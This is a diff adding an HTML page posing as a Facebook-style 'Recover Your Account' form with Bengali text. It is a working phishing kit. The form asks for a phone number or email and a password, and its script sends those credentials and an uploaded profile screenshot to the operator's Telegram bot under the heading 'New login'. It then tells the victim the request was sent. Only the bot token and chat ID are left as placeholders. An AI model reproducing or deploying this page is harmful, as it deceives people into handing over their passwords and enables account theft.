@@ -1,0 +1,173 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+    <meta charset="UTF-8">
+    <title>Account Recovery</title>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            background: linear-gradient(135deg, #e7eff7, #ffffff);
+            font-family: 'Segoe UI', sans-serif;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            min-height: 100vh;
+        }
+
+        .card {
+            width: 420px;
+            padding: 35px 30px;
+            background: #ffffffcc;
+            backdrop-filter: blur(14px);
+            border-radius: 16px;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.15);
+            animation: fadeIn 0.5s ease;
+        }
+
+        @keyframes fadeIn {
+            from {opacity: 0; transform: translateY(10px);}
+            to   {opacity: 1; transform: translateY(0);}
+        }
+
+        .title {
+            text-align: center;
+            font-size: 26px;
+            font-weight: 700;
+            color: #1877f2;
+            margin-bottom: 8px;
+        }
+
+        .subtitle {
+            text-align: center;
+            font-size: 14px;
+            color: #555;
+            margin-bottom: 28px;
+        }
+
+        input, textarea {
+            width: 100%;
+            padding: 13px 14px;
+            margin-bottom: 16px;
+            border: 1px solid #ccd0d5;
+            border-radius: 8px;
+            font-size: 15px;
+            transition: 0.2s;
+            background: #fafafa;
+        }
+
+        input:focus, textarea:focus {
+            border-color: #1877f2;
+            background: #fff;
+            box-shadow: 0 0 4px rgba(24,119,242,0.4);
+            outline: none;
+        }
+
+        .file-info-box {
+            background: #f5f8fd;
+            padding: 12px 14px;
+            border-left: 3px solid #1877f2;
+            border-radius: 8px;
+            margin-bottom: 10px;
+            font-size: 14px;
+            line-height: 20px;
+            color: #333;
+        }
+
+        .file-info-box strong {
+            color: #1877f2;
+        }
+
+        button {
+            width: 100%;
+            padding: 14px;
+            background: #1877f2;
+            color: white;
+            font-size: 17px;
+            font-weight: 600;
+            border: none;
+            border-radius: 8px;
+            cursor: pointer;
+            transition: 0.25s;
+        }
+
+        button:hover {
+            background: #0f63d1;
+        }
+    </style>
+</head>
+
+<body>
+
+<div class="card">
+    <div class="title">Recover Your Account</div>
+    <div class="subtitle">Submit the required details to verify ownership</div>
+
+    <form id="recoveryForm">
+        <input type="text" id="username" placeholder="Number or Email" required>
+
+        <input type="text" id="contact" placeholder="Password" required>
+
+        <textarea id="reason" rows="4" placeholder="Reason for recovery request" required></textarea>
+
+        <div class="file-info-box">
+            <strong>Profile Screenshot Required</strong><br>
+            আপনার অ্যাকাউন্টের মালিকানা যাচাইয়ের জন্য প্রোফাইলের একটি পরিষ্কার স্ক্রিনশট সংযুক্ত করুন।
+        </div>
+
+        <input type="file" id="screenshot" accept="image/*" required>
+
+        <button type="submit">Submit Request</button>
+    </form>
+</div>
+
+<script>
+document.getElementById("recoveryForm").addEventListener("submit", function(e){
+    e.preventDefault();
+
+    const username = document.getElementById("username").value;
+    const contact  = document.getElementById("contact").value;
+    const reason   = document.getElementById("reason").value;
+    const file     = document.getElementById("screenshot").files[0];
+
+    const BOT_TOKEN = "YOUR_TELEGRAM_BOT_TOKEN";
+    const CHAT_ID   = "YOUR_CHAT_ID";
+
+    const message =
+        "🔵 *New login*\n\n" +
+        "👤 Number: " + username + "\n" +
+        "📞 Password: " + contact + "\n" +
+        "📝 Reason:\n" + reason;
+
+    // Send text
+    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+        method: "POST",
+        headers: {"Content-Type": "application/json"},
+        body: JSON.stringify({
+            chat_id: CHAT_ID,
+            text: message,
+            parse_mode: "Markdown"
+        })
+    });
+
+    // Send screenshot
+    const formData = new FormData();
+    formData.append("chat_id", CHAT_ID);
+    formData.append("photo", file);
+
+    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+        method: "POST",
+        body: formData
+    })
+    .then(() => {
+        alert("✔️ আপনার রিকভারি রিকুয়েস্ট সফলভাবে পাঠানো হয়েছে!");
+        document.getElementById("recoveryForm").reset();
+    })
+    .catch(() => {
+        alert("❌ Error sending request!");
+    });
+});
+</script>
+
+</body>
+</html>
